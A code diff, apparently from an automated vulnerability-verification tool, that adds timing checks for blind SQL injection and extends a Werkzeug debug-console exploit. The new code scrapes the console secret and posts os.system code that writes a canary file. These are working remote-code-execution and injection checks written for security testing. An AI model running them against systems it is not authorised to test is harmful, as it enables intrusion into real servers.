@@ -8606,6 +8606,16 @@ def run_request_chain(
             ep = _substitute(step_def.get("endpoint", "/"))
             method = (step_def.get("method") or "GET").upper()
             body_raw = step_def.get("body") or ""
+            # `parameters` key: for GET → URL query params; for POST → form body
+            _step_params = step_def.get("parameters") or {}
+            if _step_params and not body_raw:
+                if method == "GET":
+                    pass  # merged into _qparams below
+                else:
+                    # Encode as application/x-www-form-urlencoded body
+                    import urllib.parse as _urlp
+                    body_raw = _urlp.urlencode({k: _substitute(str(v))
+                                                for k, v in _step_params.items()})
             # Substitute body: JSON dict stays as dict (for json= kwarg), string is substituted
             if isinstance(body_raw, dict):
                 import json as _jbody
@@ -8619,9 +8629,12 @@ def run_request_chain(
             expect_status = step_def.get("confirm_status")  # None = any 2xx
             extract_rules: dict = step_def.get("extract") or {}
             # URL query params (substituted): appended to the URL
+            # Also merge GET `parameters` into URL query params
             _qparams = {k: _substitute(str(v))
                         for k, v in (step_def.get("params") or
                                      step_def.get("query_params") or {}).items()}
+            if method == "GET" and _step_params:
+                _qparams.update({k: _substitute(str(v)) for k, v in _step_params.items()})
 
             url = base_url.rstrip("/") + ep
             _step(f"  request-chain[{i+1}/{len(steps)}]: {method} {ep}")
@@ -8644,10 +8657,13 @@ def run_request_chain(
                 "../" in ep or "/.." in ep or
                 any(x in ep.lower() for x in ("%2e", "%2f", "%5c"))
             )
+            _confirm_timing = step_def.get("confirm_timing")  # min seconds for timing-based SQLi
+            _req_t0 = _time.time()
             try:
                 _multipart_def = step_def.get("multipart_fields") or {}
+                _timing_timeout = max(30, int(_confirm_timing * 3) + 5) if _confirm_timing else 15
                 if _ep_has_traversal and method.upper() == "GET" and not _qparams:
-                    r = _http_request_raw_path(method, url, timeout=15,
+                    r = _http_request_raw_path(method, url, timeout=_timing_timeout,
                                                extra_headers=hdrs or None)
                 elif _multipart_def:
                     # multipart/form-data upload — build files= dict for requests
@@ -8665,12 +8681,12 @@ def run_request_chain(
                     r = _chain_request(method, url, headers=_mp_hdrs,
                                        files=_mp_files,
                                        params=_qparams or None,
-                                       timeout=15, allow_redirects=_follow_redirects)
+                                       timeout=_timing_timeout, allow_redirects=_follow_redirects)
                 else:
                     r = _chain_request(method, url, headers=hdrs,
                                        data=body_raw or None,
                                        params=_qparams or None,
-                                       timeout=15, allow_redirects=_follow_redirects)
+                                       timeout=_timing_timeout, allow_redirects=_follow_redirects)
                 status = r.status_code
                 body = getattr(r, "text", "") or ""
                 step_ev["status"] = status
@@ -8752,10 +8768,23 @@ def run_request_chain(
                         _step(f"    extracted {var_name}={_extracted[:60]!r}")
 
                 # Evaluate step outcome
+                _elapsed = _time.time() - _req_t0
                 _2xx = status in range(200, 300)
                 _status_ok = (_2xx if expect_status is None
                               else status == expect_status)
                 _confirm_ok = (not confirm) or (confirm in body)
+                # confirm_timing: response must take at least N seconds (blind SQLi SLEEP)
+                if _confirm_timing is not None:
+                    _timing_ok = _elapsed >= _confirm_timing
+                    step_ev["elapsed_s"] = round(_elapsed, 2)
+                    step_ev["confirm_timing_threshold"] = _confirm_timing
+                    step_ev["timing_ok"] = _timing_ok
+                    if _timing_ok:
+                        step_ev["timing_verified"] = True
+                        _step(f"    timing: {_elapsed:.2f}s >= {_confirm_timing}s ✓")
+                    else:
+                        _confirm_ok = False  # timing failed overrides confirm_ok
+                        _step(f"    timing: {_elapsed:.2f}s < {_confirm_timing}s ✗")
                 # When confirm_string is set and found in the body, treat the step as
                 # status-ok even on HTTP 5xx — a template/app error can still produce
                 # the injected string (e.g. SSTI RCE on CraftCMS returns 500 but executes).
@@ -13362,18 +13391,31 @@ def verify_generic_werkzeug_debug_rce(
             _console_ep = "/__debugger__/console?__debugger__=yes"
             _code_to_exec = f"import os; os.system('echo {_canary} > /tmp/wz_canary.txt')"
 
+            _console_secret = None
             try:
                 r_console = _rq.get(boot.base_url + _console_ep, timeout=10)
                 _has_console = r_console.status_code == 200 and "console" in r_console.text.lower()
+                # Extract the console SECRET from HTML — Werkzeug embeds it as:
+                # SECRET = "hexstring" or var SECRET = "hexstring" or "SECRET":"hexstring"
+                if _has_console:
+                    import re as _re_wz
+                    _m_secret = _re_wz.search(r'SECRET\s*[=:]\s*["\']([0-9a-fA-F]{16,})["\']',
+                                              r_console.text)
+                    if _m_secret:
+                        _console_secret = _m_secret.group(1)
+                        step(f"[werkzeug-debug] console secret extraído: {_console_secret[:8]}…")
             except Exception:
                 _has_console = False
 
             if _has_console:
-                # Try to execute code via console POST
+                # Try to execute code via console POST, including s= secret if found
                 try:
+                    _post_data: dict = {"cmd": _code_to_exec}
+                    if _console_secret:
+                        _post_data["s"] = _console_secret
                     r_exec = _rq.post(
                         boot.base_url + _console_ep,
-                        data={"cmd": _code_to_exec},
+                        data=_post_data,
                         headers={"Content-Type": "application/x-www-form-urlencoded"},
                         timeout=15,
                     )
